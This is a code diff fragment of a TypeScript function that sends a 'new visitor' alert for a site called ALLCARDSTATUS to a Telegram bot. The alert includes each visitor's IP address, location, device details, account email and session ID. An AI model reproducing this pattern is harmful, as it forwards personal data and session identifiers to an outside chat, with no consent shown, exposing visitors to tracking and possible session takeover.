+  const locationParts = [visitor.city, visitor.region, visitor.country].filter(
+    (v) => v && String(v).trim().length > 0
+  );
+  const locationStr = locationParts.length > 0 ? locationParts.join(', ') : 'Unknown';
+  const deviceParts = [visitor.deviceType, visitor.os, visitor.browser].filter(Boolean);
+  const deviceStr = deviceParts.length > 0 ? deviceParts.join(' · ') : 'Unknown Device';
+  const screenStr = [visitor.screen, visitor.viewport ? `Viewport ${visitor.viewport}` : null]
+    .filter(Boolean)
+    .join(' · ');
+  const langTzStr = [visitor.language, visitor.timezone].filter(Boolean).join(' · ') || 'Unknown';
+  const referrerStr = visitor.referrer?.trim() || 'Direct / Bookmarked';
+  const pageStr = visitor.fullUrl?.trim() || visitor.landingPath || '/';
+  const userStr = visitor.userEmail?.trim() || 'Guest Visitor';
+  const timeStr = visitor.createdAt ? new Date(visitor.createdAt).toUTCString() : new Date().toUTCString();
+
+  let htmlText = `<b>👁️ NEW VISITOR ARRIVED ON ALLCARDSTATUS</b>\n\n`;
+  htmlText += `<b>🌐 Page:</b> <code>${escapeHtml(visitor.landingPath || '/')}</code>\n`;
+  if (pageStr !== visitor.landingPath) {
+    htmlText += `<b>🔗 URL:</b> ${escapeHtml(pageStr)}\n`;
+  }
+  htmlText += `<b>↩️ Referrer:</b> ${escapeHtml(referrerStr)}\n`;
+  htmlText += `<b>📍 Location:</b> ${escapeHtml(locationStr)}\n`;
+  htmlText += `<b>🛰️ IP Address:</b> <code>${escapeHtml(visitor.ip || 'Unknown')}</code>\n`;
+  htmlText += `<b>📱 Device:</b> ${escapeHtml(deviceStr)}\n`;
+  if (screenStr) htmlText += `<b>🖥️ Screen:</b> ${escapeHtml(screenStr)}\n`;
+  htmlText += `<b>🗣️ Language / TZ:</b> ${escapeHtml(langTzStr)}\n`;
+  htmlText += `<b>👤 Account:</b> ${escapeHtml(userStr)}\n`;
+  if (visitor.sessionId) htmlText += `<b>🆔 Session:</b> <code>${escapeHtml(visitor.sessionId)}</code>\n`;
+  htmlText += `\n<b>⏰ Arrived:</b> ${escapeHtml(timeStr)}`;
+
+  let plainText = `👁️ NEW VISITOR ARRIVED ON ALLCARDSTATUS\n\n`;
+  plainText += `Page: ${visitor.landingPath || '/'}\n`;
+  plainText += `URL: ${pageStr}\n`;
+  plainText += `Referrer: ${referrerStr}\n`;
+  plainText += `Location: ${locationStr}\n`;
+  plainText += `IP Address: ${visitor.ip || 'Unknown'}\n`;
+  plainText += `Device: ${deviceStr}\n`;
+  if (screenStr) plainText += `Screen: ${screenStr}\n`;
+  plainText += `Language / TZ: ${langTzStr}\n`;
+  plainText += `Account: ${userStr}\n`;
+  if (visitor.sessionId) plainText += `Session: ${visitor.sessionId}\n`;
+  plainText += `\nArrived: ${timeStr}`;
+
+  try {
+    const res = await fetch(`https://api.telegram.org/bot${botToken}/sendMessage`, {
+      method: 'POST',
+      headers: { 'Content-Type': 'application/json' },
+      body: JSON.stringify({
+        chat_id: chatId,
+        text: htmlText.slice(0, 3900),
+        parse_mode: 'HTML',
+        disable_web_page_preview: true,
+      }),
+    });
+    const data = (await res.json()) as any;
+    if (data.ok) {
+      return { success: true };
+    }
+
+    const fallbackRes = await fetch(`https://api.telegram.org/bot${botToken}/sendMessage`, {
+      method: 'POST',
+      headers: { 'Content-Type': 'application/json' },
+      body: JSON.stringify({
+        chat_id: chatId,
+        text: plainText.slice(0, 3900),
+        disable_web_page_preview: true,
+      }),
+    });
+    const fallbackData = (await fallbackRes.json()) as any;
+    return fallbackData.ok
+      ? { success: true }
+      : { success: false, message: fallbackData.description || 'Failed to notify Telegram' };
+  } catch (err: any) {
+    return { success: false, message: err?.message || 'Telegram visitor alert failed' };
+  }
+}
+
